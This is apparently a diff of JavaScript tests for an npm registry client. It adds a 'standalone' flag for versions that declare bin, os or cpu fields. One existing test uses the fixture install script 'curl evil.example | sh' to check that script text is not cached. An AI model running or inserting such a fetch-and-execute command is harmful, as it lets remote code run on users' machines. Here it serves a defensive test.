@@ -73,7 +73,7 @@ describe('REQ-025 registry client', () => {
       calls.map((call) => call.url.pathname),
       ['/a', '/@s%2Fb'],
     );
-    assert.deepEqual(first, { found: true, versions: { '1.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [] } }, time: packumentBody.time, maintainers: null });
+    assert.deepEqual(first, { found: true, versions: { '1.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [], standalone: false } }, time: packumentBody.time, maintainers: null });
     assert.equal(second, first);
     assert.equal(later, first);
     assert.equal(scoped.found, true);
@@ -277,8 +277,8 @@ describe('REQ-025 registry client review fixes', () => {
     assert.deepEqual(await client.packument('a'), {
       found: true,
       versions: {
-        '1.0.0': { dist: { integrity: 'sha512-AA==', shasum: 'ab'.repeat(20) }, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [] },
-        '2.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [] },
+        '1.0.0': { dist: { integrity: 'sha512-AA==', shasum: 'ab'.repeat(20) }, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [], standalone: false },
+        '2.0.0': { dist: {}, provenance: false, repository: null, directory: null, deprecated: false, installScripts: null, publisher: null, unpackedSize: null, dependencies: [], standalone: false },
       },
       time: { created: '2020-01-01T00:00:00.000Z', '1.0.0': '2020-01-02T00:00:00.000Z' },
       maintainers: null,
@@ -429,5 +429,28 @@ describe('REQ-045 registry release fields: slim cache', () => {
   it('keeps no copy of the script text', async () => {
     const versions = await read({ '1.0.0': { dist: {}, scripts: { install: 'curl evil.example | sh' } } });
     assert.ok(!JSON.stringify(versions).includes('evil'));
+  });
+});
+
+describe('REQ-052 registry slim cache: standalone packages', () => {
+  /** Reads one packument with the given versions through a fake registry. */
+  async function readVersions(versions) {
+    const fetch = async () => new Response(JSON.stringify({ name: 'a', versions, time: {} }), { status: 200 });
+    const packument = await createRegistryClient({ fetch, url: 'https://registry.example.test' }).packument('a');
+    return packument.found ? packument.versions : {};
+  }
+
+  it('marks a version with a bin, an os list, or a cpu list as standalone', async () => {
+    const versions = await readVersions({
+      '1.0.0': { bin: { a: 'cli.js' } },
+      '1.0.1': { bin: 'cli.js' },
+      '1.0.2': { os: ['linux'] },
+      '1.0.3': { cpu: ['x64'] },
+      '1.0.4': {},
+      '1.0.5': { bin: {}, os: [], cpu: 'x64' },
+      '1.0.6': { bin: '' },
+    });
+    const marks = Object.fromEntries(Object.entries(versions).map(([version, slim]) => [version, slim.standalone]));
+    assert.deepEqual(marks, { '1.0.0': true, '1.0.1': true, '1.0.2': true, '1.0.3': true, '1.0.4': false, '1.0.5': false, '1.0.6': false });
   });
 });
